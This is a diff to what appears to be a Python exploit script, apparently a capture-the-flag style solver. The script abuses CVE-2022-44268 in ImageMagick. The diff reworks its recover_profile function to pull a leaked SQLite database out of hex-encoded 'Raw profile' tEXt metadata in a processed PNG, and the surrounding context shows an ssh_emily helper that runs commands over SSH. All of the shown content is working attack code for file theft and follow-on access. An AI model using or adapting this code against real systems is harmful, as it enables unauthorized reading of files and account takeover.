@@ -72,21 +72,23 @@ def recover_profile(png_data: bytes) -> bytes:
         kind = png_data[offset + 4:offset + 8]
         payload = png_data[offset + 8:offset + 8 + size]
         offset += size + 12
-        if kind != b"zTXt" or bytes([0]) not in payload:
+        if kind != b"tEXt" or bytes([0]) not in payload:
             continue
-        keyword, rest = payload.split(bytes([0]), 1)
-        if not keyword.startswith(b"Raw profile type") or len(rest) < 2 or rest[0] != 0:
+        keyword, value = payload.split(bytes([0]), 1)
+        if not keyword.lower().startswith(b"raw profile type"):
             continue
         try:
-            text = zlib.decompress(rest[1:]).decode("ascii", "ignore")
-            lines = text.splitlines()
-            hex_lines = [line.strip() for line in lines[2:] if re.fullmatch(r"[0-9a-fA-F ]+", line.strip())]
-            raw = bytes.fromhex("".join(hex_lines))
+            lines = value.decode("latin-1").splitlines()
+            if len(lines) < 4:
+                continue
+            # ImageMagick's Raw profile tEXt value is:
+            # blank line, profile name, decimal byte length, then hex data.
+            raw = bytes.fromhex("".join(lines[3:]))
             if raw.startswith(b"SQLite format 3" + bytes([0])):
                 return raw
-        except (ValueError, zlib.error):
+        except ValueError:
             continue
-    raise AssertionError("CVE-2022-44268 did not return the requested SQLite file in Raw profile metadata")
+    raise AssertionError("CVE-2022-44268 did not return the requested SQLite file in Raw profile tEXt metadata")
 
 
 def ssh_emily(password: str, command: str) -> str:
